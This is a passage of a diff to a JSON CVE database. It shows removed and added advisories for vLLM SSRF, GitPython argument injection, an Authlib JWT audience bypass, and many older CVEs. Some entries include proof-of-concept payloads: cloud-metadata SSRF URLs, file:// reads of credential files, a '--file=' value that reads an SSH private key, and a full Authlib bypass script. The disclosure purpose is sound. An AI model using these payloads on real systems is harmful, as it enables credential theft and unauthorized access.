-        "https://github.com/HKUDS/LightRAG/pull/3437",
-        "https://github.com/HKUDS/LightRAG/commit/8bf032a5200f293b482dd945d436e25cd08bd953",
-        "https://github.com/HKUDS/LightRAG/releases/tag/v1.5.5"
-      ],
-      "vulnerableProducts": [
-        "lightrag-hku pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-73560",
-      "summary": "### Summary\n\n`vllm/transformers_utils/processors/mimo_v2_omni.py` — the multimodal processor for `MiMoV2OmniForCausalLM` — issues `requests.get(...)` directly on user-supplied image and audio URL strings and `Image.open(...)` on user-supplied local paths, **without** the SSRF / `allowed_local_media_path` checks that `vllm.multimodal.utils.MediaConnector` was hardened with in **GHSA-qh4c-xf7m-gxfc**, **GHSA-v359-jj2v-j536**, and **GHSA-pf3h-qjgv-vcpr**.\n\nThis is the same bug class as those three published advisories, in a code path the patches missed. When a user passes a URL or local-file string through `multi_modal_data` (e.g. `LLM.generate(multi_modal_data={\"image\": \"http://...\"})`), the processor takes the unsanitized string and dispatches it without any URL-scheme allowlist, network-target allowlist, size cap, or local-path allowlist.\n\n### Details\n\n**File:** `vllm/transformers_utils/processors/mimo_v2_omni.py` (current `main`)\n\n**Sink 1 — image SSRF + local-file read (`_fetch_image`, lines 231–249):**\n\n```python\ndef _fetch_image(src: Any) -> Image.Image:\n    if isinstance(src, Image.Image):\n        return _to_rgb(src)\n    if isinstance(src, bytes):\n        return _to_rgb(copy.deepcopy(Image.open(BytesIO(src))))\n    if isinstance(src, str):\n        if src.startswith((\"http://\", \"https://\")):\n            r = requests.get(src, timeout=30)              # SSRF: no allowlist, follows redirects\n            r.raise_for_status()\n            return _to_rgb(copy.deepcopy(Image.open(BytesIO(r.content))))\n        if src.startswith(\"file://\"):\n            return _to_rgb(Image.open(src[7:]))            # arbitrary local file read\n        if src.startswith(\"data:image\"):\n            ...\n        return _to_rgb(Image.open(src))                    # fallback also opens local files\n    raise ValueError(f\"Unrecognized image source: {type(src)}\")\n```\n\n**Sink 2 — audio SSRF (around line 471):**\n\n```python\nelif audio.startswith((\"http://\", \"https://\")):\n    r = requests.get(audio, timeout=30)                    # SSRF: same pattern\n    r.raise_for_status()\n    file_obj = io.BytesIO(r.content)\n```\n\n**Reachability.** `_fetch_image` is invoked from `MiMoVLProcessor.process_image`:\n\n```python\ndef process_image(self, image: ImageInput) -> torch.Tensor:\n    kw = self._resolve_img_kw(image)\n    src = image.image\n    if isinstance(src, (str, bytes)):\n        src = _fetch_image(src)\n    ...\n```\n\n`MiMoVLProcessor` is wrapped by `MiMoV2OmniMultiModalProcessor` and registered for the `MiMoV2OmniForCausalLM` model architecture (`vllm/model_executor/models/mimo_v2_omni.py:1169`). Whenever a user passes a string into `multi_modal_data[\"image\"]` (or `[\"audio\"]`) for this model, the unsanitized URL/path reaches the sink.\n\n**Comparison to the recent fixes.** The remediation pattern adopted in the three earlier advisories was to route every external resource fetch through `MediaConnector`, which checks `allowed_local_media_path` and applies SSRF protection before issuing the network request. `chat_utils.py` (lines 838, 902, 924, 963, 1053, 1081) already uses `self._connector.fetch_image / fetch_audio / fetch_video`. The model processor in `mimo_v2_omni.py` was added later and skipped the connector — it calls `requests.get` and `Image.open` directly. Result: the public OpenAI chat-completion path is protected, but library use (`LLM.generate(multi_modal_data=...)`), batch processing, and any other path that lets a string reach the processor receive no protection.\n\n### Impact\n\n1. **SSRF — internal-network probing / cloud-metadata theft.** Standard `requests.get` follows redirects and accepts any URL. An attacker who controls a `multi_modal_data` value can:\n   - read AWS / GCP / Azure instance metadata (e.g. `http://169.254.169.254/latest/meta-data/iam/security-credentials/`),\n   - probe internal services on the vLLM host (`http://127.0.0.1:<port>`, `http://10.x.y.z`),\n   - exfiltrate via DNS / HTTP timing oracles even when the body is rejected by `Image.open`.\n2. **Arbitrary local file read** via `file://path` (line 242) and the unguarded fallback `Image.open(src)` (line 248). Any file readable by the vLLM process is reachable through the model pipeline; with suitable formats this exposes `/etc/passwd`, `~/.aws/credentials`, etc.\n3. **Server-side traffic generation / amplification** by hammering arbitrary URLs from the vLLM host, with a 30-second timeout per request.\n\n### Suggested remediation\n\nReplace direct `requests.get` and bare `Image.open` paths with `MediaConnector.fetch_image` / `fetch_audio_async` (or pass the inputs through `MediaConnector` before they reach the processor):\n\n```python\n# vllm/transformers_utils/processors/mimo_v2_omni.py\nfrom vllm.multimodal.utils import MediaConnector\n\n_connector = MediaConnector()\n\ndef _fetch_image(src):\n    if isinstance(src, Image.Image):\n        return _to_rgb(src)\n    if isinstance(src, bytes):\n        return _to_rgb(copy.deepcopy(Image.open(BytesIO(src))))\n    if isinstance(src, str):\n        return _to_rgb(_connector.fetch_image(src))   # delegates to the hardened path\n    raise ValueError(f\"Unrecognized image source: {type(src)}\")\n```\n\nSame change for the audio loader at line 471. This re-uses the SSRF allowlist, `allowed_local_media_path` policy, and size caps that the previous patches added.\n\nAlternative: forbid `str` `src` from reaching the processor and require all multi-modal pre-processing to go through `chat_utils.py` / `MediaConnector` before hitting the model. Larger surface change, but completes the architectural fix.\n\n### Discovery\n\nStatic review on `vllm@main` (HEAD as of 2026-04-30) — found by triaging the file list against the three recent SSRF advisories: the `mimo_v2_omni.py` processor, added after those fixes, reintroduced the same bypass class.\n\n### Reporter\n\nIevgen Bondarenko — `sactransport2000@gmail.com` — GitHub `@ibondarenko1`",
-      "cvssScore": 6.5,
-      "severity": "Medium",
-      "published": "2026-09-08",
-      "modified": "2026-09-08",
-      "cwe": {
-        "cwe_id": "CWE-918",
-        "name": "Server-Side Request Forgery (SSRF)"
-      },
-      "references": [
-        "https://github.com/vllm-project/vllm/security/advisories/GHSA-4hhp-h66f-j5j7",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-73560",
-        "https://github.com/vllm-project/vllm/pull/43117",
-        "https://github.com/vllm-project/vllm/commit/54503ecec0f3ac31e5ecfc5f28652e4cc42307b5",
-        "https://github.com/vllm-project/vllm/releases/tag/v0.26.0"
-      ],
-      "vulnerableProducts": [
-        "vllm pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-78679",
-      "summary": "## Summary\n`TagReference.create()` forwards a caller-influenced positional `reference` value into `git tag` without it ever being inspected by the unsafe-option guard, allowing an arbitrary file read (the file's contents are returned in-band as the annotated tag message). This is an incomplete-fix bypass of commit `3af0c251` (the fix for GHSA-3f7w-8rr8-f37f's tag instance).\n\n## Root Cause\nThe fix `3af0c251` added `unsafe_git_tag_options = [\"--file\",\"-F\"]` and a guard call, but the guard is `Git.check_unsafe_options(options=Git._option_candidates([], kwargs), unsafe_options=...)` at `git/refs/tag.py:139` — it passes an EMPTY args list and inspects **kwargs only**. The dangerous values `path` and `reference` are POSITIONALS (`args = (path, reference)`, tag.py:156), placed before any `--`. A user-influenced `reference=\"--file=<path>\"` therefore reaches `git tag` as the exact `--file` option the fix intended to block, creating an annotated tag whose message is the file's contents.\n\n## Impact\nArbitrary local file read at the privileges of the host process; contents returned in-band via `tagref.tag.message`. Requires the embedding application to forward a caller-influenced `reference` value into `TagReference.create()` (pure VALUE control — the CVE-2026-42215 threat model). Default `allow_unsafe_options=False`.\n\n## Proof of Concept\n```python\nfrom git import TagReference\nt = TagReference.create(repo, \"vpwn\", reference=\"--file=/home/app/.ssh/id_rsa\")\nprint(t.tag.message)   # contents of the file\n```\n\n## Attack Chain\n1. Entry: app calls `TagReference.create(repo, name, reference=<user>)` with `reference=\"--file=/home/app/.ssh/id_rsa\"`.\n2. Check: `Git.check_unsafe_options(_option_candidates([], kwargs), [\"--file\",\"-F\"])` @ tag.py:137-141. Guard: denylist includes `--file`/`-F`. Bypass proof: `_option_candidates` receives `args=[]` → the positional `reference` is never a candidate (the kwarg spelling `file=\"…\"` IS blocked; only the positional escapes).\n3. Sink: `repo.git.tag(*args, **kwargs)` @ tag.py:158 → no `--`. argv (observed): `['git','tag','-f','vpwn','--file=<secret>']`.\n4. Impact: annotated tag created; `tagref.tag.message` == file contents (arbitrary file read).\n\n## Bypass Evidence\nIndependently reproduced (independent test harness, git 2.43.0, default `allow_unsafe_options=False`): `TagReference.create(repo,'vp','--file=<secret>')` → PASSED; `tag.message == 'GATE_SECRET_LINE_A\\nGATE_SECRET_LINE_B'`. Control: `TagReference.create(..., file='<secret>')` ��� `UnsafeOptionError: --file is not allowed`. Fix-commit read: `3af0c251` adds `_option_candidates([], kwargs)` (empty args → positional never a candidate).\n\n## Affected Versions\n`GitPython <= 3.1.58` (sink present verbatim on the latest release tag; `git diff 3.1.57..HEAD` touches only test files).\n\n## Suggested Fix\nInclude the positional `reference` (and `path`) in the option-candidate list passed to `check_unsafe_options`, or place a `--` separator before the positional arguments in `TagReference.create()`.\n\nReported by **zx (Jace)** — GitHub: @manus-use",
-      "cvssScore": 6.5,
-      "severity": "Medium",
-      "published": "2026-09-08",
-      "modified": "2026-09-08",
-      "cwe": {
-        "cwe_id": "CWE-88",
-        "name": "Improper Neutralization of Argument Delimiters in a Command ('Argument Injection')"
-      },
-      "references": [
-        "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-3wxw-xv34-2frg",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-78679",
-        "https://github.com/gitpython-developers/GitPython/pull/2208",
-        "https://github.com/gitpython-developers/GitPython/commit/1b0d2d9b91575f7db44ef4ff58ac37fc9335e5f6",
-        "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.59"
-      ],
-      "vulnerableProducts": [
-        "GitPython pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0591",
-      "summary": "Directory traversal vulnerability in AOL Instant Messenger (AIM) 4.8 beta and earlier allows remote attackers to create arbitrary files and execute commands via a Direct Connection with an IMG tag with a SRC attribute that specifies the target filename.",
+      "id": "CVE-2001-0251",
+      "summary": "The Web Publishing feature in Netscape Enterprise Server 3.x allows remote attackers to cause a denial of service via the REVLOG command.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2002-06-18",
+      "published": "2001-06-02",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0203.html",
-        "http://www.iss.net/security_center/static/8870.php",
-        "http://www.securityfocus.com/bid/4526",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0203.html",
-        "http://www.iss.net/security_center/static/8870.php"
+        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0422.html",
+        "http://www.securityfocus.com/bid/2294",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6003",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0422.html",
+        "http://www.securityfocus.com/bid/2294"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0592",
-      "summary": "AOL Instant Messenger (AIM) allows remote attackers to steal files that are being transferred to other clients by connecting to port 4443 (Direct Connection) or port 5190 (file transfer) before the intended user.",
+      "id": "CVE-2003-0514",
+      "summary": "Apple Safari allows remote attackers to bypass intended cookie access restrictions on a web application via \"%2e%2e\" (encoded dot dot) directory traversal sequences in a URL, which causes Safari to send the cookie outside the specified URL subsets, e.g. to a vulnerable application that runs on the same server as the target application.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2002-06-18",
+      "published": "2004-04-15",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://online.securityfocus.com/archive/1/269006",
-        "http://www.securityfocus.com/bid/4574",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/8931",
-        "http://online.securityfocus.com/archive/1/269006",
-        "http://www.securityfocus.com/bid/4574"
+        "http://archives.neohapsis.com/archives/vulnwatch/2004-q1/0056.html",
+        "http://lists.grok.org.uk/pipermail/full-disclosure/2004-March/018475.html",
+        "http://archives.neohapsis.com/archives/vulnwatch/2004-q1/0056.html",
+        "http://lists.grok.org.uk/pipermail/full-disclosure/2004-March/018475.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1195",
-      "summary": "Cross-site scripting vulnerability (XSS) in the PHP interface for ht://Check 1.1 allows remote web servers to insert arbitrary HTML, including script, via a web page.",
-      "cvssScore": 4.3,
+      "id": "CVE-2000-0694",
+      "summary": "pgxconfig in the Raptor GFX configuration tool allows local users to gain privileges via a symlink attack.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0463.html",
+        "http://www.osvdb.org/5740",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0463.html",
+        "http://www.osvdb.org/5740"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0695",
+      "summary": "Buffer overflows in pgxconfig in the Raptor GFX configuration tool allow local users to gain privileges via command line options.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0463.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0463.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0696",
+      "summary": "The administration interface for the dwhttpd web server in Solaris AnswerBook2 does not properly authenticate requests to its supporting CGI scripts, which allows remote attackers to add user accounts to the interface by directly calling the admin CGI script.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/sun/2000-q3/0001.html",
+        "http://seclists.org/bugtraq/2000/Aug/0105.html",
+        "http://www.s21sec.com/en/avisos/s21sec-004-en.txt",
+        "http://www.securityfocus.com/bid/1554",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5069"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0697",
+      "summary": "The administration interface for the dwhttpd web server in Solaris AnswerBook2 allows interface users to remotely execute commands via shell metacharacters.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/sun/2000-q3/0001.html",
+        "http://seclists.org/bugtraq/2000/Aug/0105.html",
+        "http://www.iss.net/security_center/static/5058.php",
+        "http://www.s21sec.com/en/avisos/s21sec-004-en.txt",
+        "http://www.securityfocus.com/bid/1556"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0053",
+      "summary": "Multiple content security gateway and antivirus products allow remote attackers to bypass content restrictions via MIME messages that use fields that use RFC2047 encoding, which may be interpreted differently by mail clients.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2004-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=109520704408739&w=2",
+        "http://www.uniras.gov.uk/vuls/2004/380375/mime.htm",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17331",
+        "http://marc.info/?l=bugtraq&m=109520704408739&w=2",
+        "http://www.uniras.gov.uk/vuls/2004/380375/mime.htm"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-114618",
+      "summary": "## Description\n\n### Summary\n\nAuthlib's default RFC 7523 JWT bearer grant leaves `get_audiences()` empty, so `verify_claims()` only checks that an `aud` claim *exists* instead of requiring it to match the current authorization server's token endpoint. An attacker holding a legitimately issued JWT assertion for *any* audience can present it to a different authorization server sharing the same signing key and obtain an access token.\n\nTo be completely transparent, AI tools helped surface it. However, we have independently reproduced and carefully validated the issue. We follow responsible disclosure practices and are sharing this privately.\n\n### Affected Entrypoints\n\n- `authlib.oauth2.rfc7523.JWTBearerGrant` — default `get_audiences()` returns empty list\n- `authlib.jose.jwt.decode()` with `claims_options` for audience validation\n- `authlib.integrations.flask_oauth2.ResourceProtector.validate_request()` when audience checking is enabled\n\n### Exploit Path\n\n```\n1. Attacker authenticates to Service A (low-privilege)\n2. Authorization server issues JWT with \"aud\": \"https://evil.test/token\"\n3. Attacker presents this assertion to Service B's token endpoint\n4. Service B uses default JWTBearerGrant (get_audiences() = [])\n5. verify_claims() only checks aud *exists*, not its value\n6. Service B issues an access token — audience bypass achieved\n```\n\n### Proof of Concept\n\n```python\n#!/usr/bin/env python3\n\"\"\"\nDemonstrates that the default JWTBearerGrant accepts JWT assertions\nwhose audience does not match the token endpoint, while a strict\naudience override correctly rejects them.\n\"\"\"\nimport json\nimport os\nimport sys\n\nfrom joserfc.jwk import KeySet, OctKey\n\nWRONG_AUDIENCE = \"https://evil.test/token\"\nEXPECTED_AUDIENCE = \"https://provider.test/token\"\nGRANT_TYPE = \"urn:ietf:params:oauth:grant-type:jwt-bearer\"\n\ndef build_and_exercise(strict_audience: bool) -> tuple[int, dict]:\n    from authlib.oauth2.rfc7523 import JWTBearerGrant as BaseJWTBearerGrant\n    # Uses Authlib's own Flask test fixtures\n    from tests.flask.test_oauth2.models import Client, User, db\n    from tests.flask.test_oauth2.oauth2_server import (\n        create_authorization_server, create_flask_app,\n    )\n\n    class JWTBearerGrant(BaseJWTBearerGrant):\n        def resolve_issuer_client(self, issuer):\n            return Client.query.filter_by(client_id=issuer).first()\n\n        def resolve_client_public_key(self, client):\n            return KeySet([\n                OctKey.import_key(\"foo\", {\"kid\": \"1\"}),\n                OctKey.import_key(\"bar\", {\"kid\": \"2\"}),\n            ])\n\n        def authenticate_user(self, subject):\n            return None\n\n        def has_granted_permission(self, client, user):\n            return True\n\n        # Only override get_audiences when testing strict mode\n        if strict_audience:\n            def get_audiences(self):\n                return [EXPECTED_AUDIENCE]\n\n    app = create_flask_app()\n    os.environ[\"AUTHLIB_INSECURE_TRANSPORT\"] = \"true\"\n\n    with app.app_context():\n        db.init_app(app)\n        db.create_all()\n\n        user = User(username=\"demo-user\")\n        db.session.add(user)\n        db.session.commit()\n\n        client = Client(\n            user_id=user.id,\n            client_id=\"client-id\",\n            client_secret=\"client-secret\",\n        )\n        client.set_client_metadata({\n            \"scope\": \"profile\",\n            \"redirect_uris\": [\"https://client.test/authorized\"],\n            \"grant_types\": [GRANT_TYPE],\n        })\n        db.session.add(client)\n        db.session.commit()\n\n        server = create_authorization_server(app)\n        server.register_grant(JWTBearerGrant)\n\n        # Sign assertion with WRONG audience\n        assertion = JWTBearerGrant.sign(\n            \"foo\",\n            issuer=\"client-id\",\n            audience=WRONG_AUDIENCE,  # <-- Not the expected audience\n            subject=None,\n            header={\"alg\": \"HS256\", \"kid\": \"1\"},\n        )\n\n        rv = app.test_client().post(\n            \"/oauth/token\",\n            data={\"grant_type\": GRANT_TYPE, \"assertion\": assertion},\n        )\n        body = json.loads(rv.data)\n        db.session.remove()\n        db.drop_all()\n        return rv.status_code, body\n\ndef main() -> int:\n    # Test 1: Default grant (no audience enforcement)\n    vuln_status, vuln_body = build_and_exercise(strict_audience=False)\n\n    # Test 2: Strict audience grant (correct behavior)\n    strict_status, strict_body = build_and_exercise(strict_audience=True)\n\n    result = {\n        \"wrong_audience\": WRONG_AUDIENCE,\n        \"expected_audience\": EXPECTED_AUDIENCE,\n        \"vulnerable_status\": vuln_status,\n        \"vulnerable_body\": vuln_body,\n        \"strict_status\": strict_status,\n        \"strict_body\": strict_body,\n    }\n    print(json.dumps(result, indent=2, sort_keys=True))\n\n    if (\n        vuln_status == 200\n        and \"access_token\" in vuln_body\n        and strict_body.get(\"error\") == \"invalid_grant\"\n    ):\n        print(\n            \"POC_SUCCESS: default JWTBearerGrant issued an access token for \"\n            \"an assertion whose aud did not match the token endpoint, while \"\n            \"strict audience validation rejected the same assertion.\"\n        )\n        return 0\n\n    print(\"POC_FAILURE: expected token issuance under default grant \"\n          \"and invalid_grant under strict audience control.\")\n    return 1\n\nif __name__ == \"__main__\":\n    raise SystemExit(main())\n```\n\n### Observed Result\n\n- **Default grant (vulnerable):** HTTP 200, `access_token` issued despite `aud: \"https://evil.test/token\"`\n- **Strict grant (fixed):** HTTP 400, `error: \"invalid_grant\"` — correctly rejects mismatched audience\n- Confirms the default `get_audiences()` returns empty, so audience validation is effectively skipped\n\n### Impact\n\n- **Vulnerability Type:** CWE-287 — Improper Authentication\n- An attacker with a valid JWT assertion for *any* service can use it to obtain tokens from a *different* service sharing the same signing keys\n- Particularly dangerous in **microservice architectures** where services share identity infrastructure\n- Enables unauthorized access escalation across trust boundaries\n- The vulnerability is in the *default behavior* — most integrations won't override `get_audiences()`\n### Credit\nReported by a security research team from the University of Sydney, focusing on detecting open source software vulnerabilities.\nLiyi Zhou: https://lzhou1110.github.io/\nZiyue Wang: https://zyy0530.github.io/\nStrick: https://str1ckl4nd.github.io/\nMaurice: https://maurice.busystar.org/\nChenchen Yu: https://7thparkk.github.io/",
+      "cvssScore": 5.2,
       "severity": "Medium",
-      "published": "2002-10-28",
+      "published": "2026-10-22",
+      "modified": "2026-10-30",
+      "cwe": {
+        "cwe_id": "CWE-287",
+        "name": "Improper Authentication"
+      },
+      "references": [
+        "https://github.com/authlib/authlib/releases/tag/v1.9.0",
+        "https://github.com/authlib/authlib/commit/e3bd41cb29dcfee434453b135ffb487884baeedf",
+        "https://github.com/authlib/authlib/pull/945",
+        "https://github.com/authlib/authlib/security/advisories/GHSA-fch4-3c6x-j4gc"
+      ],
+      "vulnerableProducts": [
+        "authlib PyPI"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0450",
+      "summary": "Format string vulnerability in the printlog function in log2mail before 0.2.5.2 allows local users or remote attackers to execute arbitrary code via format string specifiers in a logfile monitored by log2mail.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2004-08-06",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=103184269605160&w=2",
-        "http://www.debian.org/security/2002/dsa-169",
-        "http://www.iss.net/security_center/static/10089.php",
-        "http://www.securityfocus.com/bid/5699",
-        "http://marc.info/?l=bugtraq&m=103184269605160&w=2"
+        "http://felinemenace.org/~jaguar/advisories/log2mail.txt",
+        "http://osvdb.org/6711",
+        "http://secunia.com/advisories/11768",
+        "http://secunia.com/advisories/11769",
+        "http://www.debian.org/security/2004/dsa-513"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-2283",
-      "summary": "Microsoft Windows XP with Fast User Switching (FUS) enabled does not remove the \"show processes from all users\" privilege when the user is removed from the administrator group, which allows that user to view processes of other users.",
-      "cvssScore": 1.9,
-      "severity": "Low",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": "CWE-264",
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-11/0361.html",
-        "http://www.securityfocus.com/bid/6280",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10736",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-11/0361.html",
-        "http://www.securityfocus.com/bid/6280"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0707",
-      "summary": "SQL injection vulnerability in editusers.cgi in Bugzilla 2.16.x before 2.16.6, and 2.18 before 2.18rc1, allows remote attackers with privileges to grant membership to any group to execute arbitrary SQL.",
-      "cvssScore": 7.5,
+      "id": "CVE-2004-0453",
+      "summary": "Format string vulnerability in the monitor \"memory dump\" command in VICE 1.6 to 1.14 allows local users to cause a denial of service (emulator crash) and possibly execute arbitrary code via format string specifiers in an output string.",
+      "cvssScore": 7.2,
       "severity": "High",
-      "published": "2004-07-27",
+      "published": "2004-08-06",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://bugzilla.mozilla.org/show_bug.cgi?id=244272",
-        "http://marc.info/?l=bugtraq&m=108965446813639&w=2",
-        "http://www.securityfocus.com/bid/10698",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16668",
-        "http://bugzilla.mozilla.org/show_bug.cgi?id=244272"
+        "http://marc.info/?l=bugtraq&m=108723630730487&w=2",
+        "http://www.securityfocus.com/bid/10543",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16404",
+        "http://marc.info/?l=bugtraq&m=108723630730487&w=2",
+        "http://www.securityfocus.com/bid/10543"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-0708",
-      "summary": "MoinMoin 1.2.1 and earlier allows remote attackers to gain privileges by creating a user with the same name as an existing group that has higher privileges.",
-      "cvssScore": 7.5,
+      "id": "CVE-2004-0460",
+      "summary": "Buffer overflow in the logging capability for the DHCP daemon (DHCPD) for ISC DHCP 3.0.1rc12 and 3.0.1rc13 allows remote attackers to cause a denial of service (server crash) and possibly execute arbitrary code via multiple hostname options in (1) DISCOVER, (2) OFFER, (3) REQUEST, (4) ACK, or (5) NAK messages, which can generate a long string when writing to a log file.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2004-08-06",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=108795911203342&w=2",
+        "http://marc.info/?l=bugtraq&m=108843959502356&w=2",
+        "http://marc.info/?l=bugtraq&m=108938625206063&w=2",
+        "http://secunia.com/advisories/23265",
+        "http://www.kb.cert.org/vuls/id/317350"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-1396",
+      "summary": "Vulnerability in integer multiplication emulation code on SPARC architectures for SunOS 4.1 through 4.1.2 allows local users to gain root access or cause a denial of service (crash).",
+      "cvssScore": 7.2,
       "severity": "High",
-      "published": "2004-07-27",
+      "published": "1992-07-21",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://secunia.com/advisories/11807",
-        "http://sourceforge.net/tracker/index.php?func=detail&aid=948103&group_id=8482&atid=108482",
-        "http://www.gentoo.org/security/en/glsa/glsa-200407-09.xml",
-        "http://www.osvdb.org/6704",
-        "http://www.securityfocus.com/bid/10568"
+        "http://www.cert.org/advisories/CA-1992-15.html",
+        "http://www.iss.net/security_center/static/7150.php",
+        "http://www.securityfocus.com/bid/49",
+        "http://www.cert.org/advisories/CA-1992-15.html",
+        "http://www.iss.net/security_center/static/7150.php"
       ],
-      "vulnerableProducts": [],
+      "vulnerableProducts": [
+        "unknown"
+      ],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-0709",
-      "summary": "HP OpenView Select Access 5.0 through 6.0 does not correctly decode UTF-8 encoded unicode characters in a URL, which could allow remote attackers to bypass access restrictions.",
-      "cvssScore": 7.5,
+      "id": "CVE-1999-1395",
+      "summary": "Vulnerability in Monitor utility (SYS$SHARE:SPISHR.EXE) in VMS 5.0 through 5.4-2 allows local users to gain privileges.",
+      "cvssScore": 7.2,
       "severity": "High",
-      "published": "2004-07-27",
+      "published": "1992-11-17",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.kb.cert.org/vuls/id/205766",
-        "http://www.securityfocus.com/advisories/6774",
-        "http://www.securityfocus.com/bid/10414",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16247",
-        "http://www.kb.cert.org/vuls/id/205766"
+        "http://osvdb.org/59332",
+        "http://www.cert.org/advisories/CA-1992-18.html",
+        "http://www.cert.org/advisories/CA-92.16.VMS.Monitor.vulnerability",
+        "http://www.iss.net/security_center/static/7136.php",
+        "http://www.securityfocus.com/bid/51"
+      ],
+      "vulnerableProducts": [
+        "unknown"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-1021",
+      "summary": "NFS on SunOS 4.1 through 4.1.2 ignores the high order 16 bits in a 32 bit UID, which allows a local user to gain root access if the lower 16 bits are set to 0, as fixed by the NFS jumbo patch upgrade.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "1992-12-30",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/117&type=0&nav=sec.sba",
+        "http://www.cert.org/advisories/CA-1992-15.html",
+        "http://www.securityfocus.com/bid/47",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/82",
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/117&type=0&nav=sec.sba"
+      ],
+      "vulnerableProducts": [
+        "unknown"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-1507",
+      "summary": "Sun SunOS 4.1 through 4.1.3 allows local attackers to gain root access via insecure permissions on files and directories such as crash.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "1993-02-03",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.cert.org/advisories/CA-1993-03.html",
+        "http://www.securityfocus.com/bid/59",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/521",
+        "http://www.cert.org/advisories/CA-1993-03.html",
+        "http://www.securityfocus.com/bid/59"
+      ],
+      "vulnerableProducts": [
+        "unknown"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0196",
+      "summary": "Multiple buffer overflows in Samba before 2.2.8a may allow remote attackers to execute arbitrary code or cause a denial of service, as discovered by the Samba team and a different vulnerability than CVE-2003-0201.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2003-05-05",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=104973186901597&w=2",
+        "http://marc.info/?l=bugtraq&m=104974612519064&w=2",
+        "http://www.debian.org/security/2003/dsa-280",
+        "http://www.mandriva.com/security/advisories?name=MDKSA-2003:044",
+        "http://www.redhat.com/support/errata/RHSA-2003-137.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0358",
